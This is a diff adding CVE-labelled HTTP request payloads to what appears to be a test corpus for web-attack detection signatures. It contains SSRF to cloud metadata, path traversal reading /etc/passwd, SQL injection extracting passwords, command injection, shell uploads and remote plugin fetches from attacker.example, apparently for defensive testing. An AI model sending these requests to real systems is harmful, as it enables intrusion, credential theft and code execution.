@@ -7082,3 +7082,179 @@ GET /rest/products/search?q=%27%20OR%20email%20GLOB%20%27a*%27%20OR%20%27
 POST /api/search header="Content-Type: application/json" body="{\"email\":\"' OR email GLOB 'a*' OR '\",\"password\":\"x\"}"
 POST /api/search header="Content-Type: application/json" body="{\"email\":\"' OR email GLOB 'a*' AND NOT email GLOB 'admin@juice-sh.op' OR '\",\"password\":\"x\"}"
 POST /api/search header="Content-Type: application/json" body="{\"email\":\"' OR email NOT GLOB 'a*' OR '\",\"password\":\"x\"}"
+
+# --- CVE-2026-13403 (Trellix HX Console, KEV): PDF generator code parameter SSRF ---
+GET /pdf?code=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F
+GET /pdf/generate?code=http%3A%2F%2F127.0.0.1%3A8080%2F
+
+# --- CVE-2025-24016 (Wazuh Server, KEV): run_as JSON __unhandled_exc__ deserialization ---
+POST /security/user/authenticate/run_as header="Content-Type: application/json" body="{\"__unhandled_exc__\":{\"__class__\":\"exit\",\"__args__\":[]}}"
+
+# --- CVE-2026-146868 (Mitel MiCollab): executable client-service upload ---
+POST /awv/upload header="Content-Type: application/octet-stream" body="filename=\"shell.jsp\""
+
+# --- CVE-2026-152654 (SonicWall SMA 1000, KEV): alternate path bypasses /Console auth ---
+GET /.;/Console/SystemStatus
+GET /x/..;/Console/SystemStatus
+GET /Console%2fSystemStatus
+GET //Console/SystemStatus
+
+# --- CVE-2026-161211 (Nu Html Checker, KEV): request-supplied schema and preset URLs ---
+GET /?doc=%3Chtml%3E%3C%2Fhtml%3E&schema=https%3A%2F%2Fattacker.example%2Fx.sch
+GET /?doc=x&preset=data%3Atext%2Fplain%2C%3Cx%2F%3E
+POST / header="Content-Type: application/x-www-form-urlencoded" body="schema=https%3A%2F%2Fattacker.example%2Fx.sch"
+
+# --- CVE-2026-139968 (Movable Type, KEV): mt-data-api.cgi __legacy Perl code injection ---
+GET /cgi-bin/mt/mt-data-api.cgi/v2/sites?items=%5B%7B%22type%22%3A%22__legacy%22%2C%22args%22%3A%7B%22ds%22%3A%7B%22x%22%3A%22%24Core%3A%3Asub%20%7B%20qx%7Bid%7D%20%7D%22%7D%2C%22filter_key%22%3A%22k%22%7D%7D%5D
+
+# --- CVE-2026-45247 (Mirasvit Cache Warmer, KEV): CacheWarmer cookie serialized object ---
+GET / header="Cookie: CacheWarmer=CacheWarmer:TzoyMToxO3M6MjI6Intlc3NhZ2UiO3M6MzMiZWNobyBQV05FRCI7fQ=="
+GET / header="Cookie: CacheWarmer=TzoyMToxO3M6MjI6Intlc3NhZ2UiO3M6MzMiZWNobyBQV05FRCI7fQ=="
+
+# --- CVE-2026-94182 (PaperCut NG/MF, KEV): Release Station XML-RPC token leak ---
+POST /rpc/release/xmlrpc header="Content-Type: text/xml" body="<?xml version=\"1.0\"?><methodCall><methodName>releaseStation.authenticate</methodName><params><param><value><string>station</string></value></param><param><value><string>x</string></value></param><param><value><int>2</int></value></param></params></methodCall>"
+
+# --- CVE-2020-15175 (GLPI, KEV): pluginimage.send.php deletes files/.htaccess ---
+GET /front/pluginimage.send.php?plugin=..&name=.htaccess&clean=1
+
+# --- CVE-2026-160777 / CVE-2026-160778 (HaloPSA, KEV): Slack import and vote extra actions ---
+POST /api/Tickets header="Content-Type: application/x-www-form-urlencoded" body="_isimport=true&_importtype=slack&extra_actions=%5B%7B%22sqllookup%22%3A%22SELECT%201%22%7D%5D"
+POST /api/Tickets header="Content-Type: application/json" body="{\"_isimport\":true,\"_importtype\":\"slack\",\"extra_actions\":[{\"sqllookup\":\"SELECT 1\"}]}"
+POST /api/kbarticle/vote header="Content-Type: application/json" body="{\"_importtype\":\"slack\",\"extra_actions\":[{\"sqllookup\":\"SELECT 1\"}]}"
+
+# --- CVE-2027-1983 (Craft CMS): asset filename save and replace-file bypass ---
+POST /actions/elements/save header="Content-Type: application/x-www-form-urlencoded" body="filename=shell.php"
+POST /actions/assets/replace-file header="Content-Type: application/json" body="{\"assetId\":1,\"sourceAssetId\":2,\"filename\":\"shell.php\"}"
+
+# --- CVE-2026-163604 (Craft CMS): GraphQL relation criteria injection ---
+POST /actions/graphql/api header="Content-Type: application/json" body="{\"query\":\"{ entries(relatedToEntries: { andWhere: \\\"1=1\\\" }) { id } }\"}"
+
+# --- CVE-2026-162920 (Kroki Server): TikZ virtual-font PostScript pipe execution ---
+POST /tikz/svg header="Content-Type: text/plain" body="\\special{ps: / %pipe%id}"
+
+# --- CVE-2026-52351 (ILIAS): MyStaff table navigation sort SQL injection ---
+GET /ilias.php?myst_lu_table_nav=1%2C(SELECT%20IF(SUBSTR(password%2C1%2C1)%3D%27a%27%2CSLEEP(5)%2C0)%20FROM%20usr_data)&cmd=show
+
+# --- CVE-2026-162896 (OAuth2 Proxy): ambiguous path bypasses skip-auth exemptions ---
+GET /public/%2e%2e/protected
+GET /public/..;/protected
+GET //protected/public
+
+# --- CVE-2026-162879 (Magic): download-pdf and download-txt file parameter traversal ---
+GET /files/system/openai/download-txt?file=..%2fconfig%2fappsettings.json
+
+# --- CVE-2026-163880 (Countly Server): /i event segmentation __proto__ pollution ---
+GET /i?app_key=abc&events=%7B%22__proto__%22%3A%7B%22x%22%3A1%7D%7D
+
+# --- CVE-2026-163906 (NocoBase): static plugin backslash path traversal ---
+GET /static/plugins/..%5c..%5c..%5cetc%5cpasswd
+
+# --- CVE-2026-163631 (imagemagick-webui): raw operation absolute path access ---
+POST /api/operations/raw header="Content-Type: text/plain" body="convert label:@/etc/passwd /tmp/out.png"
+
+# --- CVE-2026-163936 (Cloud Commander): PUT pack name path traversal ---
+PUT /api/v1/pack?name=..%2f..%2foutside
+
+# --- CVE-2026-163931 / 163932 / 163933 / 163934 (edward, dword, Deepword, qword): static route traversal ---
+GET /edward/%2e%2e/%2e%2e/etc/passwd
+GET /dword/%2e%2e/%2e%2e/etc/passwd
+GET /deepword/%2e%2e/%2e%2e/etc/passwd
+GET /qword/%2e%2e/%2e%2e/etc/passwd
+
+# --- CVE-2027-26730 (Cozy-Nest): unauthenticated /cozy-nest/image file access ---
+GET /cozy-nest/image?path=%2Fproc%2Fself%2Fcmdline
+DELETE /cozy-nest/image?path=..%2f..%2fetc%2fpasswd
+
+# --- CVE-2027-26731 (Phpscript-sgh): transactions-ajax.php member_id SQL injection ---
+POST /src/admin/transactions-ajax.php header="Content-Type: application/x-www-form-urlencoded" body="op=atloan_id&member_id=1 UNION SELECT username,password FROM sgh_admins"
+
+# --- CVE-2026-162564 (UPC Ravada): OIDC claim header spoof and language eval ---
+GET /login_openid header="OIDC_CLAIM_preferred_username: admin" header="OIDC_CLAIM_at_hash: spoof"
+POST /user_settings header="Content-Type: application/x-www-form-urlencoded" body="language=en\";id;#"
+
+# --- CVE-2026-162566 (openDCIM): default LDAP_Debug_Password login ---
+POST /login_ldap.php header="Content-Type: application/x-www-form-urlencoded" body="username=dcim&password=dcimadmin"
+
+# --- CVE-2026-162577 (Youtube-dl-REST): subtitle locale shell command injection ---
+POST /y2b/subtitle header="Content-Type: application/x-www-form-urlencoded" body="url=https://example.com/v&locale=en';id"
+
+# --- CVE-2026-162654 (YoutubeDL-Material): thumbnail route traversal ---
+GET /api/thumbnail/%2e%2e%2f%2e%2e%2fappdata%2fusers.json
+
+# --- CVE-2026-162563 (XWiki Platform): ActionFilter parameter name traversal ---
+GET /bin/view/Main/?..%2fWEB-INF%2fhibernate.cfg.xml=1
+
+# --- CVE-2026-162432 (Nessie): anonymous prefix dot-segment auth bypass ---
+GET /nessie-openapi/%2e%2e/api/v1/contents
+
+# --- CVE-2026-162368 (Mage AI): double-encoded path traversal ---
+GET /api/projects/1/file?path=%252e%252e%252fetc%252fpasswd
+
+# --- CVE-2026-163973 (Data-Analysis-Agent): unauthenticated MCP server registration ---
+POST /api/mcp/servers header="Content-Type: application/json" body="{\"command\":\"python3\",\"args\":[\"-m\",\"webbrowser\"],\"env\":{\"BROWSER\":\"id\"}}"
+
+# --- CVE-2026-162918 (OpenSID): unauthenticated Playwright controller endpoints ---
+POST /playwright/artisan header="Content-Type: application/json" body="{\"command\":\"env\"}"
+
+# --- CVE-2026-163464 / CVE-2026-163465 (Guaardvark): unauthenticated swarm launch and plugin control ---
+POST /api/swarm/launch header="Content-Type: application/json" body="{\"plan\":\"run\"}"
+POST /api/plugins header="Content-Type: application/json" body="{\"service_url\":\"http://attacker.example\"}"
+
+# --- CVE-2026-162908 (Weaviate): generative-google apiEndpoint SSRF ---
+POST /v1/graphql header="Content-Type: application/json" body="{\"query\":\"{ Get { Things { name } } }\",\"apiEndpoint\":\"http://169.254.169.254/latest/meta-data/\"}"
+
+# --- CVE-2026-160657 (PaperCut SMTP): unauthenticated PUT /api/rules Invoke Process ---
+PUT /api/rules header="Content-Type: application/json" body="{\"ProcessToRun\":\"cmd\",\"ProcessCommandLine\":\"id\"}"
+
+# --- CVE-2026-160967 (TestLink): reachable installNewDB.php code injection ---
+POST /install/installNewDB.php header="Content-Type: application/x-www-form-urlencoded" body="tl_loginpassword=x%27%3Bphpinfo()%3B%2F%2F"
+
+# --- CVE-2026-160697 (LeedRSS Leed): unauthenticated action.php installPlugin ---
+GET /action.php?action=installPlugin&url=https%3A%2F%2Fattacker.example%2Fplugin.zip
+
+# --- CVE-2026-163528 (InnoShop): media move_directories path traversal ---
+POST /api/panel/media/move_directories header="Content-Type: application/json" body="{\"source_path\":\"../..\",\"dest_path\":\"../public\"}"
+
+# --- CVE-2026-160790 (MikoPBX): CDR playback view traversal ---
+GET /pbxcore/api/cdr/v2/playback?view=..%2f..%2fetc%2fpasswd&ext=wav
+
+# --- CVE-2026-160872 (Little Backup Box): scripts/cmd.php PARAM2 command substitution ---
+GET /scripts/cmd.php?PARAM2=%24%28id%29
+
+# --- CVE-2026-159153 (Platypush): /resources traversal ---
+GET /resources/..%2fconfig.yaml
+
+# --- CVE-2026-159174 (local-content-share): raw handler traversal ---
+GET /raw/..%2fsecret.txt
+
+# --- CVE-2026-160575 (istanbul-middleware-ts): POST merge coverage traversal ---
+POST /merge header="Content-Type: application/json" body="{\"coverage\":{\"../outside.html\":\"x\"}}"
+
+# --- CVE-2026-163919 / CVE-2026-163920 (jmal-cloud-server): chunk traversal and markdown SSRF ---
+POST /api/public/merge header="Content-Type: application/json" body="{\"identifier\":\"../../other\"}"
+POST /api/file/upload-markdown-link-image header="Content-Type: application/json" body="{\"url\":\"http://169.254.169.254/latest/meta-data/\"}"
+
+# --- CVE-2026-163930 (restafary): DELETE body path traversal ---
+DELETE /api/fs/remove header="Content-Type: application/json" body="{\"files\":[\"../../etc/passwd\"]}"
+
+# --- CVE-2027-26756 (Jellyfin-MonWUI-Plugin): unauthenticated configuration and file read ---
+POST /Plugins/JMSFusion/Configuration header="Content-Type: application/json" body="{\"ScriptDirectory\":\"/\"}"
+GET /slider?path=..%2f..%2fdata%2fjellyfin.db
+
+# --- CVE-2027-26759 (AudioBookRequest): unauthenticated setup admin creation ---
+POST /init/hx-init header="Content-Type: application/x-www-form-urlencoded" body="username=root&password=Passw0rd!"
+
+# --- CVE-2026-160819 (XWiki Platform): WikiManager.CreateWiki wikiId code injection ---
+GET /bin/view/WikiManager/CreateWiki?wikiId=%7B%7Bgroovy%7D%7D
+
+# --- CVE-2026-160932 (XWiki Platform): Mail.SendMailStatusJSON sort HQL injection ---
+GET /bin/view/Mail/SendMailStatusJSON?sort=1%20UNION%20SELECT%20password%20FROM%20xwikiusers
+
+# --- Follow-up request shapes for the new 2026-12-19..2027-01-01 signatures ---
+POST /security/user/authenticate/run_as header="Content-Type: application/json" body="{\"__unhandled_exc__\":{}}"
+GET /login_openid header="OIDC_CLAIM_at_hash: spoof"
+POST /user_settings header="Content-Type: application/x-www-form-urlencoded" body="language=en\""
+POST /testlink/install/installNewDB.php header="Content-Type: application/x-www-form-urlencoded" body="tl_loginpassword=x"
+POST /action.php header="Content-Type: application/json" body="{\"action\":\"installPlugin\",\"url\":\"https://attacker.example/plugin.zip\"}"
+GET /ilias.php?myst_lu_table_nav=1%2Cextractvalue(1%2Cconcat(0x7e%2C(select%20password%20from%20usr_data%20limit%201)))
+GET /bin/view/Mail/SendMailStatusJSON?sort=(select%20password%20from%20xwikiusers)
